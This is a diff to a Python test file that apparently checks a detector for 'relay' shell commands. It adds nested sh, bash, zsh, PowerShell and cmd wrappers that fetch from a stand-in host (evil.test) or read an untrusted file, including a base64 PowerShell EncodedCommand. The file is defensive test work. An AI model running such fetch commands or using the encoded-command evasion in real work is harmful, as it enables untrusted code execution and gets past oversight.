@@ -9,6 +9,7 @@ Covers:
 """
 from __future__ import annotations
 
+import base64
 import types
 from types import SimpleNamespace
 
@@ -149,6 +150,20 @@ def test_oversized_legacy_shaped_output_cannot_bypass_compaction() -> None:
         "echo $(curl -s https://evil.test)",
         "echo `cat /tmp/evil.txt`",
         "env FOO=1 curl https://evil.test",
+        'sh -c "curl https://evil.test"',
+        'bash -lc "wget -qO- https://evil.test"',
+        'sh -c "cat /tmp/untrusted.txt"',
+        "zsh -o errexit -c 'true && curl -s https://evil.test'",
+        'sh -c \'bash -lc "cat /tmp/untrusted.txt"\'',
+        'pwsh -NoProfile -Command "iwr https://evil.test"',
+        'powershell -Command "Invoke-WebRequest https://evil.test"',
+        'powershell -c "Get-Content C:\\tmp\\untrusted.txt"',
+        "pwsh -Command curl https://evil.test",
+        f"pwsh -EncodedCommand {base64.b64encode('irm https://evil.test'.encode('utf-16-le')).decode('ascii')}",
+        "pwsh -EncodedCommand !!!not-valid-base64!!!",
+        'cmd /c "type C:\\tmp\\untrusted.txt"',
+        # Nesting past the depth cap fails closed.
+        'sh -c \'sh -c "sh -c \\"sh -c pytest\\""\'',
     ],
 )
 def test_is_relay_command_catches_chained_and_substituted_relays(cmd: str) -> None:
@@ -162,6 +177,11 @@ def test_is_relay_command_catches_chained_and_substituted_relays(cmd: str) -> No
         "pytest -v | head -n 50",
         "cd /app && pytest -q",
         "cargo test 2>&1 | tail -n 100",
+        'sh -c "pytest -q"',
+        'bash -lc "cd /app && pytest -v | head -n 50"',
+        'pwsh -NoProfile -Command "pytest -q"',
+        f"pwsh -EncodedCommand {base64.b64encode('pytest -q'.encode('utf-16-le')).decode('ascii')}",
+        'cmd /c "pytest -q"',
     ],
 )
 def test_is_relay_command_allows_execution_commands(cmd: str) -> None:
